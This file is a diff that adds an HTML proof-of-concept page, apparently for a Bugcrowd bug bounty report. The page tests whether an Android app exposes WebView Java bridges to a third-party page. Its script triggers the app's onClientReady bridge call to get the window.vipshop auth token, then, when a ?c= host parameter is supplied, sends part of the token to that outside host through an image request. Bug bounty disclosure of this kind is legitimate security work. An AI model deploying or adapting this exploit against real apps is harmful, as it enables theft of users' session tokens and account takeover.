@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bugcrowd PoC - TroolAntrax</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 16px; background: #fff; color: #111; }
+  h1 { font-size: 18px; margin: 0 0 4px; }
+  .sub { color: #555; font-size: 13px; margin-bottom: 14px; }
+  .row { padding: 10px 12px; border: 1px solid #ddd; border-radius: 8px; margin: 8px 0; font-size: 14px; }
+  .ok { background: #fff3cd; border-color: #e0b100; }
+  .no { background: #f3f3f3; }
+  code { word-break: break-all; }
+</style>
+</head>
+<body>
+<h1>Bugcrowd PoC &middot; TroolAntrax</h1>
+<div class="sub">Harmless test page. It only checks what the app exposes to this third-party page.</div>
+<div id="out"></div>
+
+<script>
+(function () {
+  var out = document.getElementById('out');
+  function row(cls, html) {
+    var d = document.createElement('div');
+    d.className = 'row ' + cls;
+    d.innerHTML = html;
+    out.appendChild(d);
+  }
+  function esc(s) {
+    return String(s).replace(/[&<>"]/g, function (c) {
+      return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c];
+    });
+  }
+  function mask(t) {
+    if (typeof t !== 'string') return esc(typeof t);
+    if (t.length === 0) return '(empty string)';
+    return esc(t.slice(0, 6)) + '&hellip; (length ' + t.length + ')';
+  }
+
+  row('no', 'Page origin: <code>' + esc(location.origin) + '</code><br>Loaded in: <code>' + esc(navigator.userAgent) + '</code>');
+
+  // 1. Which Java bridges has the app attached to this page?
+  var names = ['MoaWebTokenJsBridge', 'JSBridge'];
+  var bridge = null, bridgeName = null;
+  names.forEach(function (n) {
+    var present = false;
+    try { present = typeof window[n] === 'object' && window[n] !== null; } catch (e) {}
+    row(present ? 'ok' : 'no', 'Bridge <code>' + n + '</code>: ' + (present ? '<b>PRESENT</b>' : 'not present'));
+    if (present && !bridge) { bridge = window[n]; bridgeName = n; }
+  });
+
+  // 2. Ask the app for the token, exactly as the VIP shop page would.
+  if (bridge && typeof bridge.onClientReady === 'function') {
+    try {
+      bridge.onClientReady('VIP_SHOP_PAGE_READY_ACK');
+      row('ok', 'Called <code>' + bridgeName + '.onClientReady("VIP_SHOP_PAGE_READY_ACK")</code>');
+    } catch (e) {
+      row('no', 'onClientReady failed: ' + esc(e));
+    }
+  } else if (bridge) {
+    row('no', 'Bridge found but it has no onClientReady method.');
+  }
+
+  // 3. Wait for the app to inject window.vipshop into this page.
+  var tries = 0;
+  var timer = setInterval(function () {
+    tries++;
+    var v = window.vipshop;
+    if (v && typeof v === 'object') {
+      clearInterval(timer);
+      row('ok', '<b>window.vipshop was injected into this third-party page.</b><br>Keys: <code>' +
+          esc(Object.keys(v).join(', ')) + '</code><br>token: <code>' + mask(v.token) + '</code>');
+
+      // Optional: prove the page can send it out. Only runs if you add ?c=YOUR-COLLABORATOR-HOST
+      var c = new URLSearchParams(location.search).get('c');
+      if (c && /^[a-z0-9.-]+$/i.test(c) && typeof v.token === 'string') {
+        var proof = 'len=' + v.token.length + '&p=' + encodeURIComponent(v.token.slice(0, 8));
+        new Image().src = 'https://' + c + '/vipshop?' + proof;
+        row('ok', 'Sent token length + first 8 chars to <code>' + esc(c) + '</code> (check your Collaborator).');
+      }
+    } else if (tries >= 20) {
+      clearInterval(timer);
+      row('no', 'window.vipshop did not appear within 10 seconds.');
+    }
+  }, 500);
+})();
+</script>
+</body>
+</html>
